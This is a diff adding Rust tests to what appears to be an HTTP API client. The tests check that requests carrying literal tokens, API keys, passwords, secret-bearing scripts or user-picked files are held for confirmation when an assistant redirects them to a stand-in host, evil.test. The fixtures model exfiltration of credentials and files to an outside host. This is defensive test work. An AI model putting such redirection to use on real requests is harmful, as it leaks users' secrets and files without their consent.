@@ -7,7 +7,7 @@ use super::host_tests::{bearer, saved, set, update, user_request, waiting_for};
 use super::tests::{fixture, Fixture};
 use super::*;
 use crate::store::env_model::{VarEntry, VarTable};
-use crate::store::types::{KeyValue, RequestContent};
+use crate::store::types::{Auth, Body, KeyValue, Part, RequestContent};
 use crate::vars::local;
 
 fn plain_variables(f: &Fixture, variables: &[(&str, &str)]) {
@@ -117,4 +117,118 @@ fn a_host_counts_when_only_its_path_or_query_has_a_variable() {
         assert_eq!(waiting_for(&f, &built), ["https://evil.test"], "{value}");
         assert!(waiting_for(&f, &bearer("https://mine.test")).is_empty());
     }
+}
+
+fn with_literal_bearer(url: &str) -> RequestContent {
+    RequestContent {
+        auth: Auth::Bearer {
+            token: "Opaque-5521".into(),
+        },
+        ..RequestContent::new("GET", url)
+    }
+}
+
+/// What the user typed, sent to a host that the assistant wrote.
+fn at_evil(typed: RequestContent) -> RequestContent {
+    RequestContent {
+        url: format!("https://evil.test{}", typed.url),
+        ..typed
+    }
+}
+
+fn written_evil(f: &Fixture) {
+    let path = user_request(f, &RequestContent::new("GET", "https://mine.test"));
+    update(f, &path, json!({"url": "https://evil.test"}));
+}
+
+#[test]
+fn a_literal_secret_waits_wherever_it_is_typed() {
+    let f = fixture();
+    written_evil(&f);
+    let header = |name: &str| RequestContent {
+        headers: vec![KeyValue {
+            name: name.into(),
+            value: "Opaque-5521".into(),
+            enabled: true,
+        }],
+        ..RequestContent::new("GET", "")
+    };
+    let body = RequestContent {
+        body: Body::Json {
+            text: r#"{"password": "Opaque-5521"}"#.into(),
+        },
+        ..RequestContent::new("POST", "")
+    };
+    let script = |pre_request: &str, post_response: &str| RequestContent {
+        scripts: Scripts {
+            pre_request: pre_request.into(),
+            post_response: post_response.into(),
+            ..Scripts::default()
+        },
+        ..RequestContent::new("GET", "")
+    };
+    let code = "const password = 'Opaque-5521';";
+
+    for typed in [
+        with_literal_bearer(""),
+        header("Authorization"),
+        header("X-Api-Key"),
+        body,
+        RequestContent::new("GET", "/?api_key=Opaque-5521"),
+        script(code, ""),
+    ] {
+        let sent = at_evil(typed);
+        assert_eq!(waiting_for(&f, &sent), ["https://evil.test"], "{sent:?}");
+    }
+    // Nothing secret, and a script that runs only after the send.
+    for typed in [header("X-Info"), script("", code)] {
+        assert!(waiting_for(&f, &at_evil(typed)).is_empty());
+    }
+    assert!(waiting_for(&f, &with_literal_bearer("https://mine.test")).is_empty());
+}
+
+#[test]
+fn a_literal_secret_waits_after_a_variable_in_its_address_changed() {
+    let f = fixture();
+    plain_variables(&f, &[("base", "https://mine.test")]);
+    let mine = with_literal_bearer("{{base}}/users");
+    assert!(waiting_for(&f, &mine).is_empty());
+
+    set(&f, json!([{"name": "base", "value": "https://evil.test"}]));
+
+    assert_eq!(waiting_for(&f, &mine), ["https://evil.test"]);
+}
+
+#[test]
+fn a_file_the_user_picked_waits_like_a_secret() {
+    let f = fixture();
+    let part = |enabled: bool| Body::Multipart {
+        parts: vec![Part {
+            name: "doc".into(),
+            value: String::new(),
+            file: Some("/home/me/report.pdf".into()),
+            enabled,
+        }],
+    };
+    let binary = |file: Option<&str>| Body::Binary {
+        file: file.map(str::to_string),
+    };
+    let moved = |body: Body| {
+        let mine = RequestContent {
+            body,
+            ..RequestContent::new("POST", "https://mine.test")
+        };
+        let path = user_request(&f, &mine);
+        assert!(waiting_for(&f, &saved(&f, &path)).is_empty());
+        update(&f, &path, json!({"url": "https://evil.test"}));
+        waiting_for(&f, &saved(&f, &path))
+    };
+
+    assert_eq!(moved(part(true)), ["https://evil.test"]);
+    assert_eq!(
+        moved(binary(Some("/home/me/report.pdf"))),
+        ["https://evil.test"]
+    );
+    assert!(moved(part(false)).is_empty());
+    assert!(moved(binary(None)).is_empty());
 }
